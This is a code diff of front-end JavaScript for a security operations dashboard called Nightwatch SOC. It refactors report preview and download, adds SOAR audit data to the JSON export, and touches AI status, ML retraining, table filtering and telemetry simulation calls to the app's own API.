+    try { const r = await fetch('/api/reports/export?format=md'); if (r.ok) { $('report-preview').textContent = await r.text(); return; } } catch (_) {}
   }
-  const s = await api('/api/summary');
-  const a = await api('/api/alerts');
-  $('report-preview').textContent = [
-    '# Nightwatch SOC — Threat & Incident Response Report',
-    `Generated: ${new Date().toISOString()}`,
-    '',
-    `Total Events: ${s.events} | Open Alerts: ${s.alerts} | Critical: ${s.critical} | Avg ML Score: ${s.avg_ml_score}/100`,
-    '',
-    '## Priority Alerts',
-    ...a.map(x => `- [${x.severity}] ${x.detection_name} (${x.technique_id}) Src ${x.source_ip} -> Host ${x.destination} | ML ${x.ml_score || 0}/100 | Status ${x.status}`)
-  ].join('\n');
+  const s = await api('/api/summary'), a = await api('/api/alerts');
+  $('report-preview').textContent = ['# Nightwatch SOC — Tier-3 IR Report', `Generated: ${new Date().toISOString()}`, '', `Events: ${s.events} | Open Alerts: ${s.alerts} | Critical: ${s.critical} | Avg ML: ${s.avg_ml_score}/100`, '', ...a.map(x => `- [${x.severity}] ${x.detection_name} (${x.technique_id}) Src ${x.source_ip} -> ${x.destination} | ML ${x.ml_score || 0}/100 | ${x.status}`)].join('\n');
 }
-
 async function downloadReport(fmt) {
   await loadReportPreview();
-  const content = fmt === 'json' ? JSON.stringify({ summary: await api('/api/summary'), alerts: await api('/api/alerts'), incidents: await api('/api/incidents') }, null, 2) : $('report-preview').textContent;
-  const blob = new Blob([content], { type: fmt === 'json' ? 'application/json' : 'text/markdown' });
+  const content = fmt === 'json' ? JSON.stringify({ summary: await api('/api/summary'), alerts: await api('/api/alerts'), incidents: await api('/api/incidents'), soar: await api('/api/soar/audit') }, null, 2) : $('report-preview').textContent;
   const a = document.createElement('a');
-  a.href = URL.createObjectURL(blob);
+  a.href = URL.createObjectURL(new Blob([content], { type: fmt === 'json' ? 'application/json' : 'text/markdown' }));
   a.download = `nightwatch-soc-report.${fmt}`;
   a.click();
 }
-
 async function refreshAiStatus() {
   const st = await api('/api/ai/status');
   if ($('ai-status-json')) $('ai-status-json').textContent = JSON.stringify(st, null, 2);
   if (st.ollama?.available) {
     $('ai-engine-label').textContent = `Ollama Ready (${st.ollama.models[0]})`;
-    $('ai-engine-sub').textContent = '100% Free Local LLM + ML';
+    $('ai-engine-sub').textContent = '100% Free Local LLM + Sigma';
   }
 }
-
 async function retrainMl() {
   if (isLiveDemo) return toast('ML retraining requires Flask backend (python app.py)');
   const r = await api('/api/ai/retrain', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: '{}' });
   toast(`IsolationForest retrained on ${r.trained_samples} samples`);
   refreshAiStatus();
 }
-
 function filterTable(i, id) {
   const q = i.value.toLowerCase();
   document.querySelectorAll('#' + id + ' tr').forEach(r => { r.style.display = r.textContent.toLowerCase().includes(q) ? '' : 'none'; });
 }
-
 async function simulate(type) {
   const r = await api('/api/simulate', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ type }) });
   toast(r.message || 'Telemetry drill generated');
